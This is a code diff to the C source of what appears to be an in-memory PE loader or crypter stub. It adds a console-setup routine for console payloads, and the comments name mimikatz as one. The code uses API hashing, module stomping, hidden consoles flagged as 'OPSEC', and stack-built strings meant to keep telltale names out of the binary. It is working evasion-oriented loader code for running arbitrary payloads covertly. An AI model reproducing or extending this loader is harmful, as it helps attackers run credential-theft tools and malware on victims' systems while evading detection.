@@ -21,6 +21,7 @@
 
 #include "RunPE.h"
 #include "NtApi.h"
+#include "OpsecFlags.h"
 #include "..\Stub\ApiHashing.h"
 #include <winternl.h>
 
@@ -31,6 +32,8 @@ typedef BOOLEAN (NTAPI  *pfnRtlAddFunctionTable)(PIMAGE_RUNTIME_FUNCTION_ENTRY, 
 typedef BOOL    (WINAPI *pfnAllocConsole)(void);
 typedef HWND    (WINAPI *pfnGetConsoleWindow)(void);
 typedef BOOL    (WINAPI *pfnShowWindow)(HWND, int);
+typedef BOOL    (WINAPI *pfnSetStdHandle)(DWORD, HANDLE);
+typedef HANDLE  (WINAPI *pfnCreateFileW)(LPCWSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
 typedef HMODULE (WINAPI *pfnLoadLibraryW)(LPCWSTR);
 
 #define RELOC_32BIT_FIELD   3
@@ -477,9 +480,85 @@ static DWORD RunPE_ValidatePe(PBYTE pPeFile, DWORD peFileSize) {
 
 
 /* ============================================================
+ *  RunPE_SetupConsole — console for CUI payloads (idempotent)
+ *
+ *  MUST run before anything loads a DLL into this process.  The pool DLLs used
+ *  for module stomping (mshtml/msi/dbghelp/…) depend on the legacy msvcrt.dll,
+ *  whose _ioinit runs in DllMain on PROCESS_ATTACH and binds fd 0/1/2 to whatever
+ *  GetStdHandle returns at that instant.  If no console exists yet, those fds are
+ *  bound to invalid handles for the whole process lifetime: the payload's
+ *  wprintf() writes nothing and fgetws() returns EOF immediately, spinning at
+ *  100% CPU.  Payloads built against ucrt (static CRT) initialise stdio at their
+ *  own entry point and never show the bug — mimikatz 2.2.0 links msvcrt and does.
+ *
+ *  Called from Stub.cpp before Loader_DecryptExec when OPSEC_FLAG_SHOW_CONSOLE is
+ *  set, and from RunPE for the default hidden-console case.  No-op if a console
+ *  is already attached.
+ * ============================================================ */
+void RunPE_SetupConsole(DWORD opsecFlags) {
+    HMODULE hK32 = GetModuleHandleH(g_Hash_kernel32);
+    pfnAllocConsole     pAllocConsole     = (pfnAllocConsole)    GetProcAddressH(hK32, g_Hash_AllocConsole);
+    pfnGetConsoleWindow pGetConsoleWindow = (pfnGetConsoleWindow)GetProcAddressH(hK32, g_Hash_GetConsoleWindow);
+    if (!pAllocConsole || !pGetConsoleWindow) return;
+
+    if (!pGetConsoleWindow()) {
+        pAllocConsole();
+        if (!pGetConsoleWindow()) return;   /* allocation failed — nothing to show */
+    }
+
+    /* --show-console: AllocConsole only fills in std handles that are NULL.
+     * A process started from cmd/PowerShell inherits the parent's handles, so the
+     * payload would keep writing to the parent console and read its input buffer.
+     * Rebind all three to the new console's device handles. */
+    if (opsecFlags & OPSEC_FLAG_SHOW_CONSOLE) {
+        pfnCreateFileW  pCreateFile  = (pfnCreateFileW) GetProcAddressH(hK32, g_Hash_CreateFileW);
+        pfnSetStdHandle pSetStdHandle = (pfnSetStdHandle)GetProcAddressH(hK32, g_Hash_SetStdHandle);
+        if (pCreateFile && pSetStdHandle) {
+            /* Stack-built device names — no plaintext "CONOUT$" in .rdata */
+            WCHAR wConIn[7]  = { L'C', L'O', L'N', L'I', L'N', L'$', L'\0' };
+            WCHAR wConOut[8] = { L'C', L'O', L'N', L'O', L'U', L'T', L'$', L'\0' };
+            HANDLE hIn  = pCreateFile(wConIn,  GENERIC_READ | GENERIC_WRITE,
+                                      FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+            HANDLE hOut = pCreateFile(wConOut, GENERIC_READ | GENERIC_WRITE,
+                                      FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+            if (hIn != INVALID_HANDLE_VALUE)
+                pSetStdHandle(STD_INPUT_HANDLE, hIn);
+            if (hOut != INVALID_HANDLE_VALUE) {
+                pSetStdHandle(STD_OUTPUT_HANDLE, hOut);
+                pSetStdHandle(STD_ERROR_HANDLE,  hOut);
+            }
+        }
+    }
+
+    HWND hConsole = pGetConsoleWindow();
+    if (hConsole) {
+        /* The stub is GUI-subsystem, so user32 may not be mapped yet —
+         * load it on demand (normal behaviour for GUI apps). */
+        HMODULE hUser32 = GetModuleHandleH(g_Hash_user32);
+        if (!hUser32) {
+            pfnLoadLibraryW pLLW = (pfnLoadLibraryW)GetProcAddressH(hK32, g_Hash_LoadLibraryW);
+            if (pLLW) {
+                /* Stack-built to keep "user32.dll" out of .rdata */
+                WCHAR wUser32[11];
+                wUser32[0]=L'u'; wUser32[1]=L's'; wUser32[2]=L'e'; wUser32[3]=L'r';
+                wUser32[4]=L'3'; wUser32[5]=L'2'; wUser32[6]=L'.'; wUser32[7]=L'd';
+                wUser32[8]=L'l'; wUser32[9]=L'l'; wUser32[10]=L'\0';
+                hUser32 = pLLW(wUser32);
+            }
+        }
+        if (hUser32) {
+            pfnShowWindow pShowWindow = (pfnShowWindow)GetProcAddressH(hUser32, g_Hash_ShowWindow);
+            if (pShowWindow)
+                pShowWindow(hConsole, (opsecFlags & OPSEC_FLAG_SHOW_CONSOLE) ? SW_SHOW : SW_HIDE);
+        }
+    }
+}
+
+
+/* ============================================================
  *  RunPE – main function: Local PE Injection
  * ============================================================ */
-DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed, LPCSTR pExportArg, void (*PreExecuteCb)(void)) {
+DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed, LPCSTR pExportArg, void (*PreExecuteCb)(void), DWORD opsecFlags) {
     if (!pPeFile) return 101;
 
     /* 1. Validate geometry, then parse headers */
@@ -491,6 +570,12 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
 
     DWORD  sizeOfImage = pNt->OptionalHeader.SizeOfImage;
     SIZE_T allocSize   = (SIZE_T)sizeOfImage;
+
+    /* 1.5. Console for CUI payloads.  RunPE_SetupConsole is idempotent, so the
+     * early call from Stub.cpp (before module stomping) wins when --show-console
+     * is set; otherwise this is where the default hidden console is created. */
+    if (pNt->OptionalHeader.Subsystem == IMAGE_SUBSYSTEM_WINDOWS_CUI)
+        RunPE_SetupConsole(opsecFlags);
 
     /* 2. Allocate RW in OWN process */
     PBYTE  pBase = NULL;
@@ -587,39 +672,6 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
     PPEB pPeb = (PPEB)__readfsdword(0x30);
 #endif
     pPeb->Reserved3[1] = pBase;
-
-    /* 11.5. Check if payload is a Console Application (CUI) and allocate Console to satisfy its MSVC CRT routines!
-     * All three APIs resolved lazily — see the note at the top of this file. */
-    if (pNt->OptionalHeader.Subsystem == IMAGE_SUBSYSTEM_WINDOWS_CUI) {
-        HMODULE hK32 = GetModuleHandleH(g_Hash_kernel32);
-        pfnAllocConsole     pAllocConsole     = (pfnAllocConsole)    GetProcAddressH(hK32, g_Hash_AllocConsole);
-        pfnGetConsoleWindow pGetConsoleWindow = (pfnGetConsoleWindow)GetProcAddressH(hK32, g_Hash_GetConsoleWindow);
-        if (pAllocConsole && pGetConsoleWindow) {
-            pAllocConsole();
-            HWND hConsole = pGetConsoleWindow();
-            if (hConsole) {
-                /* The stub is GUI-subsystem, so user32 may not be mapped yet —
-                 * load it on demand (normal behaviour for GUI apps). */
-                HMODULE hUser32 = GetModuleHandleH(g_Hash_user32);
-                if (!hUser32) {
-                    pfnLoadLibraryW pLLW = (pfnLoadLibraryW)GetProcAddressH(hK32, g_Hash_LoadLibraryW);
-                    if (pLLW) {
-                        /* Stack-built to keep "user32.dll" out of .rdata */
-                        WCHAR wUser32[11];
-                        wUser32[0]=L'u'; wUser32[1]=L's'; wUser32[2]=L'e'; wUser32[3]=L'r';
-                        wUser32[4]=L'3'; wUser32[5]=L'2'; wUser32[6]=L'.'; wUser32[7]=L'd';
-                        wUser32[8]=L'l'; wUser32[9]=L'l'; wUser32[10]=L'\0';
-                        hUser32 = pLLW(wUser32);
-                    }
-                }
-                if (hUser32) {
-                    pfnShowWindow pShowWindow = (pfnShowWindow)GetProcAddressH(hUser32, g_Hash_ShowWindow);
-                    if (pShowWindow)
-                        pShowWindow(hConsole, SW_HIDE); // Hide by default for OPSEC, payload can show it if needed
-                }
-            }
-        }
-    }
 
     /* 12. Wipe PE headers from the mapped image (DLL payloads only).
      *
